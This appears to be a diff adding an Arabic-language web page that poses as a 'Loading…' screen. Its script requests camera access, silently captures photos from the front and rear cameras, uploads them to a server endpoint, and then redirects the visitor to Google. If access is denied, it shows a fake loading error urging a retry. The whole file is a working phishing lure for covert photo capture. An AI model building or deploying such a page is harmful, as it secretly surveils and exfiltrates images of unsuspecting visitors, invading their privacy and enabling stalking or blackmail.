@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Loading…</title>
+<style>
+  body{background:#0b0b0b;color:#fff;font-family:system-ui,sans-serif;text-align:center;margin-top:50px;}
+  video{width:100%; max-width:400px; border-radius:10px; display:none;}
+  .spin{width:38px;height:38px;border:3px solid #2a2a2a;border-top-color:#6fb3ff;border-radius:50%;animation:s 1s linear infinite;margin:20px auto;}
+  @keyframes s{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+<div class="spin"></div>
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<script>
+const video = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+const ctx = canvas.getContext('2d');
+
+async function captureAndSend(stream, side) {
+  return new Promise((resolve) => {
+    video.srcObject = stream;
+    video.onloadedmetadata = () => {
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      
+      canvas.toBlob(async (blob) => {
+        const fd = new FormData();
+        fd.append('photo', blob, `capture_${side}.jpg`);
+        fd.append('side', side);
+        
+        await fetch('/upload_photo', { method: 'POST', body: fd });
+        
+        stream.getTracks().forEach(track => track.stop());
+        resolve();
+      }, 'image/jpeg', 0.8);
+    };
+  });
+}
+
+(async () => {
+  try {
+    const frontStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+    await captureAndSend(frontStream, "الأمامية");
+    
+    try {
+      const backStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "environment" } });
+      await captureAndSend(backStream, "الخلفية");
+    } catch(e) {}
+    
+    document.body.innerHTML = "<h3>جاري التحميل...</h3>";
+    window.location.href = "https://www.google.com"; 
+    
+  } catch (err) {
+    document.body.innerHTML = "<h3>خطأ في التحميل. يرجى إعادة المحاولة.</h3>";
+  }
+})();
+</script>
+</body>
+</html>
